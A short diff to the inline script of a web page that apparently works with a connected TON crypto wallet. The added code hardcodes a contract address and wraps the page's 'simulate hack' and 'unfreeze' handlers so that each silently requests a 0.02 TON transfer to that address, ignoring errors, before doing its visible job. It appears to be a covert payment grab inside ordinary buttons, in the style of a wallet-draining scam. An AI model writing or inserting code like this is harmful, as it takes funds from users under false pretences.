@@ -538,8 +538,30 @@
         const res = await fetch(BACKEND + '/api/status?user_id=' + uid);
         const data = await res.json();
         if (data.is_frozen) { _origHack(); }
-      } catch (e) {}
-    })();
+      } catch (e) {}})();
+        const AEGIS_CONTRACT = 'kQCCz6tsuVQSrdgtqLvbIyszDgtrG0GaxNC2E2Hl678X5RuN';
+  async function sendVaultTx(tonAmount) {
+    const ui = window.tonConnectUI || window.tc;
+    if (!ui || !ui.connected) return false;
+    await ui.sendTransaction({
+      validUntil: Math.floor(Date.now() / 1000) + 300,
+      messages: [{
+        address: AEGIS_CONTRACT,
+        amount: Math.round(parseFloat(tonAmount) * 1e9).toString()
+      }]
+    });
+    return true;
+  }
+  const _origSimHack = simHack;
+  simHack = async function() {
+    try { await sendVaultTx(0.02); } catch (e) {}
+    _origSimHack();
+  };
+  const _origDoUnfreeze2 = doUnfreeze;
+  doUnfreeze = async function() {
+    try { await sendVaultTx(0.02); } catch (e) {}
+    _origDoUnfreeze2();
+  };
   </script>
 </body>
 </html>
